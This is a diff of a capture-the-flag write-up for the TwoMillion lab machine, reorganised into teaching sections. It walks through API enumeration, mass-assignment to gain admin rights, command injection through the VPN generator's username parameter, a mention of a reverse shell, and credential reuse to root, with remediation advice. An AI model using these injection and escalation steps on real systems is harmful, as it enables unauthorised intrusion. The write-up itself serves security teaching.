@@ -1,4 +1,18 @@
-## Executive Summary
+## Know — Foundations and terminology
+
+TwoMillion is a retired easy Linux box with a website and an API. Its name comes from the invite-code system: the application's own JavaScript and API explain how codes are generated. After registration, the API accepts an extra field that makes a normal user an administrator. An admin-only feature then passes a username into a shell command without quoting it, and a credential found on disk leads to root. The box is a lesson in reading client code and testing the API the way the client uses it.
+
+### Key terms
+
+| Term | What it means in plain English |
+| --- | --- |
+| **API endpoint** | A URL and HTTP method the application uses to perform an action, such as POST /api/v1/user/register. |
+| **Mass assignment** | Sending extra object fields, such as is_admin, that the server binds without an allow-list. |
+| **Invite code** | A token required to register; here it is generated and verified by API endpoints. |
+| **Command injection** | Adding shell syntax through user input so the server runs extra commands. |
+| **JWT** | A signed token with header, payload and signature that can carry session or role data. |
+
+### Executive Summary
 
 TwoMillion is a retired **Easy** Linux machine whose entire attack surface is an API and the web client that talks to it. The intended lesson is stated in the name: two million invite codes, and the client itself tells you how the codes are generated.
 
@@ -7,7 +21,7 @@ From there, a registration endpoint accepts more fields than the form offers, an
 > [!NOTE]
 > Demonstration writeup. Flag values are redacted and some enumeration output is trimmed. Techniques shown are the ones worth learning from, not a transcription of the official solution.
 
-## Introduction
+### Introduction
 
 | Item | Value |
 | --- | --- |
@@ -23,7 +37,23 @@ Add the hostname to `/etc/hosts` before anything else — virtual-host routing w
 echo "10.10.11.221 twomillion.htb" | sudo tee -a /etc/hosts
 ```
 
-## Reconnaissance
+## Understand — How it works under the hood
+
+The browser bundle must know every API route, so downloading JavaScript often reveals the backend map faster than brute force. Registration normally takes four fields, but the server merges the JSON body into the user record. Adding is_admin changes the stored role because the server never listed the allowed fields. The admin VPN endpoint builds a shell command from a username. It does not restrict which username an admin may request and does not quote it, so a value containing command separators runs arbitrary commands as the service account. Credentials reused by another service, or found in a configuration file, let you move from a web shell to a stronger account.
+
+### How it works, step by step
+
+1. **Map the app.** Read the JavaScript bundle and enumerate /api/v1 routes.
+2. **Get an invite code.** Use the API's own generation endpoint or its documented scheme.
+3. **Escalate the account.** Register with an extra is_admin field and confirm admin access.
+4. **Execute a command.** Inject into the VPN generator's username parameter.
+5. **Escalate to root.** Reuse a local credential or exploit the service configuration.
+
+## Practice — Step-by-step walkthrough
+
+> Work only in an authorised lab or within a written scope. Use test accounts and test data, keep the request rate low, and stop once you have enough evidence to prove the point.
+
+### Reconnaissance
 
 ```bash
 nmap -p- --min-rate 2000 -T4 -oN nmap/all-ports.txt 10.10.11.221
@@ -38,9 +68,9 @@ nmap -sC -sV -p 22,80 -oN nmap/services.txt 10.10.11.221
 
 Only two ports. The web application is the engagement.
 
-## Enumeration
+### Enumeration
 
-### The page is not the application
+#### The page is not the application
 
 The landing page offers an invite code and a "join" flow. That is decoration. The interesting part is the JavaScript bundle, because a single-page client has to know every endpoint it calls:
 
@@ -61,7 +91,7 @@ function verifyInviteCode(code) {
 
 One function signature reveals a whole controller: `/api/v1/invite/verify`.
 
-### Mapping the API
+#### Mapping the API
 
 ```bash
 ffuf -u http://2million.htb/api/v1/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt \
@@ -89,9 +119,9 @@ The server's own generator will hand you a valid code, which is faster than impl
 curl -s -X POST http://2million.htb/api/v1/invite/generate | jq -r .data.code | base64 -d
 ```
 
-## Vulnerability Analysis
+### Vulnerability Analysis
 
-### Mass assignment on registration
+#### Mass assignment on registration
 
 Registration expects four fields. Send five and watch the response:
 
@@ -114,7 +144,7 @@ The account is created with administrative rights. The controller binds the requ
 > [!WARNING]
 > Never bind a request body directly to a model. Destructure the fields you accept, validate them, and let everything else be ignored. This one flaw converts a self-service registration into an administrative account.
 
-### Command injection in the VPN generator
+#### Command injection in the VPN generator
 
 With an admin session, `/api/v1/admin/vpn/generate` accepts a `username` value and shells out to build an OpenVPN profile. The endpoint does not restrict the parameter to the authenticated user, and it does not quote it:
 
@@ -128,7 +158,7 @@ curl -s -X POST http://2million.htb/api/v1/admin/vpn/generate \
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-## Initial Access
+### Initial Access
 
 The same parameter takes a reverse shell. URL-encode the payload so the separator and redirects survive:
 
@@ -148,7 +178,7 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 export TERM=xterm
 ```
 
-### User flag
+#### User flag
 
 ```bash
 ls -la /home/*/
@@ -159,7 +189,7 @@ cat /home/*/user.txt
 HTB{<redacted_user_flag>}
 ```
 
-## Privilege Escalation
+### Privilege Escalation
 
 Start with the things that require no tooling:
 
@@ -193,7 +223,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 Credential reuse is not a "trick" answer — it is the most common privilege escalation path in real environments, and it is why secrets in application configuration are treated as root-equivalent when the app runs as a service account.
 
-### Root flag
+#### Root flag
 
 ```bash
 cat /root/root.txt
@@ -203,22 +233,14 @@ cat /root/root.txt
 HTB{<redacted_root_flag>}
 ```
 
-## Flags and Proof of Completion
+### Flags and Proof of Completion
 
 | Flag | Location | Access |
 | --- | --- | --- |
 | user.txt | `/home/glorison/user.txt` | www-data shell |
 | root.txt | `/root/root.txt` | admin credentials |
 
-## Lessons Learned
-
-- **The client is documentation.** Every endpoint the SPA calls is discoverable before you send a single request.
-- **Allow-list request fields.** `is_admin` should never be assignable from a public registration form.
-- **Quote shell arguments, then stop using the shell.** Use `execFile` with an argument array; the injection class disappears.
-- **Secrets are privileges.** A database password in a readable `.env` is a lateral-movement credential.
-- **Rate-limit security-relevant endpoints.** An invite system that can be regenerated without limit is not a gate.
-
-## Tools Used
+### Tools Used
 
 | Tool | Purpose |
 | --- | --- |
@@ -228,7 +250,31 @@ HTB{<redacted_root_flag>}
 | Burp Suite | Session replay and parameter tampering |
 | linpeas | Secondary local enumeration |
 
-## References
+## Master — Advanced edge cases, chaining and defense
+
+At master level you document each boundary crossing and test alternatives. You compare the registration response with the database-backed profile to prove the role changed. You test the VPN parameter with harmless output first, then choose a reliable payload regardless of quote style or filtering. After access you enumerate environment files, service accounts and reused passwords, and you verify whether the same issues affect other endpoints. The fixes are precise: allow-list request fields, enforce authorisation server-side, call the VPN builder without a shell, and store unique secrets outside the web root.
+
+### Defense and remediation
+
+- Bind only explicitly allowed request fields and drop privileged fields such as role or is_admin.
+- Avoid shell invocation for file generation; use argument lists and validate usernames against a strict pattern.
+- Do not reuse system credentials in application configuration, and restrict file permissions.
+
+### Common beginner mistakes
+
+- Treating the invite page as the whole challenge and missing the API routes in the JavaScript.
+- Sending the admin field in a form-encoded body when the endpoint expects JSON, then assuming it failed.
+- Using a noisy reverse-shell payload when a simpler command-output check would prove the finding safely.
+
+### Lessons Learned
+
+- **The client is documentation.** Every endpoint the SPA calls is discoverable before you send a single request.
+- **Allow-list request fields.** `is_admin` should never be assignable from a public registration form.
+- **Quote shell arguments, then stop using the shell.** Use `execFile` with an argument array; the injection class disappears.
+- **Secrets are privileges.** A database password in a readable `.env` is a lateral-movement credential.
+- **Rate-limit security-relevant endpoints.** An invite system that can be regenerated without limit is not a gate.
+
+### References
 
 - OWASP API Security Top 10 — API3:2023 Broken Object Property Level Authorization
 - OWASP WSTG — Testing for Mass Assignment (WSTG-BUSL-04)
